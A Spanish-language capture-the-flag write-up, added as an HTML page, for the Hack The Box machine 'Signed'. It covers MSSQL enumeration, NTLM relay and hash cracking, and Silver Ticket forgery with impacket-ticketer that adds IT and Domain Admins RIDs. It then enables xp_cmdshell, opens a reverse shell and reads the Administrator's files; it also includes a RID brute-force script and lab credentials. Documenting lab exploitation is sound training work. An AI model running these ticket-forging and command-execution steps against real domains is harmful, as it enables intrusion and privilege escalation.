@@ -1,0 +1,206 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Signed - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Signed, una máquina medium de Hack The Box con Active Directory, SQL, RCE.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Signed</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-11-22">22 de noviembre de 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>14 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty medium">Medium</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Windows</span>
+                <span class="writeup-tag">Active Directory</span>
+                <span class="writeup-tag">SQL</span>
+                <span class="writeup-tag">RCE</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img
+              src="assets/images/writeups/signed/signed.png"
+              alt="Signed"
+              class="machine-logo"
+            />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <p>---</p>
+          <p>--- ----------</p>
+          <p>As is common in real life Windows penetration tests, you will start the Signed box with credentials for the following account which can be used to access the MSSQL service: scott / Sm230#C5NatH</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/01.png" alt="urces.html. The pkg_resources package is slated for removal as early as :" width="729" height="336" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/02.png" alt=") nmap -p- --open --min-rate 5000 -sS -n -Pn 10.10.11.90 -oG allports -vvv" width="922" height="445" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/03.png" alt="1433/tcp open ms-sql-s Microsoft SQL Server 2022 16.00.1000.00; RCO+" width="1049" height="841" loading="lazy" decoding="async"></figure>
+          <p>Apliquemos una enumeración básica</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/04.png" alt=" sudo nmap --script ms-sql-info,ms-sql-empty-password,ms-sql-xp-cmdshell,ms-sql-config,ms" width="1919" height="109" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/05.png" alt="sql.instance-port=1433,mssql.username=sa,mssql.password=,mssql. instance-name=MSSQLSERVER " width="1019" height="915" loading="lazy" decoding="async"></figure>
+          <p>Vamos a usar las credenciales que nos dieron</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/06.png" alt="urces.html. The pkg_resources package is slated for removal as early as :" width="729" height="336" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/07.png" alt="ERROR(DCO1): Line 1: The EXECUTE permission was denied on the object 'xp_cmdshell', databa" width="1356" height="91" loading="lazy" decoding="async"></figure>
+          <p>Veamos si podemos habilitar la función para ejecutar comandos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/08.png" alt="ERROR(DCO1): Line 105: User does not have permission to perform this action." width="893" height="137" loading="lazy" decoding="async"></figure>
+          <p>No tenemos permisos</p>
+          <p>Veamos si el usuario puede impersonar a otro usuario en la base de datos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/09.png" alt="SQL (scott guest@master) SELECT distinct b.name FROM sys.server_permissions a INNER JOIN " width="1885" height="94" loading="lazy" decoding="async"></figure>
+          <p>No podemos impersonar a otro usuario</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/10.png" alt="SQL (scott guest@master) SELECT * FROM OPENROWSET(BULK N'C:/Windows/System32/drivers/etc/" width="1313" height="102" loading="lazy" decoding="async"></figure>
+          <p>No podemos leer archivos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/11.png" alt="SQL (scott guest@master) SELECT name FROM master.dbo.sysdatabases" width="753" height="302" loading="lazy" decoding="async"></figure>
+          <p>No hay ninguna base de datos aparte de las por defecto</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/12.png" alt="Enterprise Evaluation Edition (64-bit) on Windows Server 2019 Standard 10.0 X64 (Build 1" width="1245" height="328" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/13.png" alt="ERROR(DCO1): Line 1: Feature 'Advanced Analytics Extensions' is not installed. Please cons" width="1509" height="153" loading="lazy" decoding="async"></figure>
+          <p>Ok parece ser que no tenemos acceso a nada</p>
+          <p>Vamos a tratar de realizar un relay y ver el hash del usuario</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/14.png" alt="/root/.pyenv/versions/3.12.11/1ib/python3.12/site-packages/impacket/version.py:12: UserWar" width="1919" height="755" loading="lazy" decoding="async"></figure>
+          <p>Nos llega como un mssqlsvc</p>
+          <p>Podemos tratar de crackearlo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/15.png" alt="OpenCL API (OpenCL 3.0 PoCL 3.1+debian Linux, NonetAsserts," width="635" height="116" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/16.png" alt="MSSQLSVC: : SIGNED: aaaaaaaaaaaaaaaa: &lt;redacted&gt;" width="1905" height="154" loading="lazy" decoding="async"></figure>
+          <p>Tenemos la contraseña de un nuevo usuario</p>
+          <p>Vamos a tratar de conectarnos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/17.png" alt="/root/.pyenv/versions/3.12.11/1ib/python3.12/site-packages/impacket/version.py:12:" width="1046" height="351" loading="lazy" decoding="async"></figure>
+          <p>Tenemos que poner lo de -windows-auth porque es una cuenta de servicio local esta</p>
+          <p>Veamos si como este usuario podemos habilitar el xp_cmdshell</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/18.png" alt="§QL (SiéﬁED{lﬁ;sqisvé guest@mas{érb EXECUTE sp_configure 'show advanced options', 1" width="870" height="90" loading="lazy" decoding="async"></figure>
+          <p>Veamos si podemos impersonar usuarios</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/19.png" alt="b'USER msdb IMPERSONATE GRANT dc_admin  MS_DataCollectorInternalUser" width="1030" height="148" loading="lazy" decoding="async"></figure>
+          <p>Podemos impersonar a dc_admin</p>
+          <p>No podemos</p>
+          <p>Ok, qué tenemos?</p>
+          <p>Pues, tenemos el NTLM Hash (la contraseña, pero podemos convertirla a NTLM hash) de una cuenta de servicio. Bien! Esto qué nos permite?</p>
+          <p>Pues, existe un ataque llamado Silver Ticket que abusa de conocer el NTLM hash  y otras cosas de una cuenta de servicio, como una cuenta de computadora para obtener un TGS (Ticket Granting Service) y con este TGS nosotros podemos entrar a determinados servicios, impersonando CUALQUIER usuario</p>
+          <p>CRAZY!!!!</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/20.png" alt="password with a SPN you can use that password to create a Silver Ticket impersonating any " width="944" height="233" loading="lazy" decoding="async"></figure>
+          <p>Fijémonos en esto</p>
+          <blockquote><p>Moreover, if you compromise an <strong>account’s password with a SPN</strong> you can use that password to create a Silver Ticket impersonating any user to that service.</p></blockquote>
+          <p>Osea, nosotros tenemos el NTLM hash de la cuenta de MSSQL Service, entonces, podemos crear un Silver ticket para impersonar cualquier usuario dentro de MSSQL</p>
+          <p>Increible!</p>
+          <p>Podemos hacerlo de la siguiente manera</p>
+          <pre data-language="bash"><code>python ticketer.py -nthash &lt;HASH&gt; -domain-sid &lt;DOMAIN_SID&gt; -domain &lt;DOMAIN&gt; -spn &lt;SERVICE_PRINCIPAL_NAME&gt; &lt;USER&gt; 
+export KRB5CCNAME=/root/impacket-examples/&lt;TICKET_NAME&gt;.ccache 
+python psexec.py &lt;DOMAIN&gt;/&lt;USER&gt;@&lt;TARGET&gt; -k -no-pass</code></pre>
+          <p>Necesitamos el DOMAIN SID del usuario mssqlvc y el RID</p>
+          <p>Con enumeración previa realizada nos dimos cuenta que el usuario IT tiene sysadmin dentro de MSSQL por lo que vamos a impersonarlo, necesitamos su SID</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/21.png" alt="SQL (SIGNED\mssqlsvc guest@master) SELECT SUSER_SID('SIGNED\IT');" width="708" height="123" loading="lazy" decoding="async"></figure>
+          <p>Y necesitamos el de nosotros</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/22.png" alt="SQL (SIGNED\mssqlsvc guest@master) SELECT SUSER_SID('SIGNED\mssqlsvc');" width="831" height="132" loading="lazy" decoding="async"></figure>
+          <p>Ahora, ambos SID debemos convertirlos a un formato legible</p>
+          <p>Podemos ayudarnos con el siguiente script</p>
+          <pre data-language="python"><code>import struct
+sid = bytes.fromhex('0105000000000005150000005b7bb0f398aa2245ad4a1ca451040000')
+print('S-{}-{}'.format(sid[0], int.from_bytes(sid[2:8], 'big')) + ''.join(['-' + str(struct.unpack('&lt;I', sid[8+i*4:12+i*4])[0]) for i in range(sid[1])]))</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/23.png" alt="print('S-{}-{}'.format(sid0, int.from_bytes(sid2:8, 'big')) + ''.join('-' + str(struc" width="1726" height="278" loading="lazy" decoding="async"></figure>
+          <p>Ese es el de IT</p>
+          <pre data-language=""><code>S-1-5-21-4088429403-1159899800-2753317549-1105</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/24.png" alt="A e /home /1 ardvartey Z/Academi a/mamiinac /maciina /content D" width="667" height="91" loading="lazy" decoding="async"></figure>
+          <p>Este es el de mssqlsvc</p>
+          <pre data-language=""><code>S-1-5-21-4088429403-1159899800-2753317549-1103</code></pre>
+          <p>Ahora, necesitamos calcular el NTLM hash de la contraseña del usuario mssqlsvc</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/25.png" alt=" python3 -c import hashlib; print(hashlib.new('md4', 'purPLE9795\!@'.encode( 'utf-16le'" width="1118" height="130" loading="lazy" decoding="async"></figure>
+          <pre data-language=""><code>&lt;redacted&gt;</code></pre>
+          <p>Entonces, podemos generar el ticket de la siguiente manera</p>
+          <pre data-language="bash"><code>impacket-ticketer -nthash &lt;redacted&gt; -domain-sid S-1-5-21-4088429403-1159899800-2753317549 -domain SIGNED.HTB -spn MSSQLSvc/DC01.SIGNED.HTB:1433 -groups 1105 -user-id 1103 mssqlsvc</code></pre>
+          <p>Entonces,</p>
+          <p>+ nthash es el hash de la cuenta a la cuál se le está emitiendo el ticket + domain-sid es la parte sin el rid (osea, de lo que obtuvimos para ambas cuentas, ambas tienen el mismo domain-sid) + mssqlsvc es el nombre que aparecerá en el ticket</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/26.png" alt="S-1-5-21-4088429403-1159899800-2753317549-1105" width="544" height="43" loading="lazy" decoding="async"></figure>
+          <p>El 1105 es el RID de la cuenta</p>
+          <p>+ spn es la cuenta a la que se está emitiendo el ticket + groups asigna privilegios de grupos al ticket, por eso ponemos el RID del grupo IT, ya que estos tienen privilegios de sysadmin dentro de mssql + user-id es el RID del usuario que queremos suplantar</p>
+          <p>Entonces, nos podemos estar preguntando, por qué nos vamos a suplantar a nosotros mismos? Ya que el RID en -user-id es del usuario mssqlsvc mismo</p>
+          <p>Bueno, es una pregunta válida, pero si recordamos, mssqlsvc non es miembro del grupo IT, con este ticket "mentimos" diciendo que sí somos miembros del grupo IT, cuando no es así.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/27.png" alt=" impacket-ticketer -nthash ef699384c3285c54128a3eelddblalcc -domain-sid S-1-5-21-40884294" width="1919" height="814" loading="lazy" decoding="async"></figure>
+          <p>Tenemos el ticket</p>
+          <p>Exportamos en XRB5CCNAME</p>
+          <p>Vamos a conectarnos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/28.png" alt="/root/.pyenv/versions/3.12.11/1ib/python3.12/site-packages/impacket/version.py:12:" width="1001" height="358" loading="lazy" decoding="async"></figure>
+          <p>Veamos si ahora podemos habilitar el xp_cmdshell</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/29.png" alt="INFO(DCO1): Line 196:" width="1358" height="216" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/30.png" alt="SQL (SIGNED\mssqlsvc dbo@master) EXEC xp_cmdshell 'whoami" width="717" height="213" loading="lazy" decoding="async"></figure>
+          <p>Tenemos el RCE</p>
+          <p>Vamos a entablarnos una reverse shell</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/31.png" alt="&lt;redacted&gt; 1AC4AMQAXADIATgASADQANAAZACK AOwAK AHMAJABYAGUAY QB" width="1085" height="690" loading="lazy" decoding="async"></figure>
+          <p>Estamos dentro</p>
+          <p>Entonces, pues cómo obtenemos la flag de root?</p>
+          <p>Bueno, recordemos que nosotros podemos impersonar cualquier grupo en el sistema con tal de tener su RID, por lo que vamos a impersonar (hacer parecer) que nuestro usuario es parte del grupo Domain Admins, Enterprise Admins</p>
+          <p>Vamos a ver su RID</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/32.png" alt="PS C:\Users\mssqlsvc\Desktop wmic group get name,sid" width="580" height="79" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/33.png" alt="Domain Controllers" width="914" height="301" loading="lazy" decoding="async"></figure>
+          <p>Tenemos sus RIDS</p>
+          <p>De no tener acceso a una shell, también podríamos brute forcearlos con el siguiente script</p>
+          <pre data-language="python"><code>#!/usr/bin/env python3
+import pymssql, struct
+
+HOST, USER, PASS = "dc01.signed.htb", "SIGNED\\mssqlsvc", "&lt;redacted&gt;"
+SID = "&lt;redacted&gt;"
+
+conn = pymssql.connect(HOST, USER, PASS, 'master')
+cur = conn.cursor()
+
+for rid in range(500, 1500):
+    sid_hex = SID + struct.pack('&lt;I', rid).hex()
+    cur.execute(f"SELECT SUSER_SNAME(0x{sid_hex})")
+    name = cur.fetchone()
+    if name and name[0]:
+        print(f"[+] {rid:&lt;6} {name[0]}")
+
+conn.close()</code></pre>
+          <p>Entonces, con los RID ya podemos obtener otro ticket</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/34.png" alt=" impacket-ticketer -nthash ef699384c3285c54128a3eelddbladcc -domain-sid S-1-5-21-40884294" width="1919" height="89" loading="lazy" decoding="async"></figure>
+          <p>Vamos a conectarnos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/35.png" alt="/root/.pyenv/versions/3.12.11/1ib/python3.12/site-packages/impacket/version.py:12:" width="980" height="395" loading="lazy" decoding="async"></figure>
+          <p>Porqué? Bueno, pues, podemos activar la opción que nos permite leer archivos desde MSSQL y como somos parte de Domain Admins, vamos a poder leer la flag de root. Es por eso que también nos hicimos parte del grupo IT, para poder activar la opción.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/36.png" alt="b# Copyright (c) 1993-2009 Microsoft Corp.\r\n#\r\n# This is a sample HOSTS file used by " width="1907" height="295" loading="lazy" decoding="async"></figure>
+          <p>Vemos que sí podemos leer archivos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/signed/37.png" alt="SQL (SIGNED\mssqlsvc dbo@master) SELECT * FROM OPENROWSET(BULK N'C:/Users/Administrator/D" width="1371" height="179" loading="lazy" decoding="async"></figure>
+        </div>
+  </article>
+</body>
+</html>
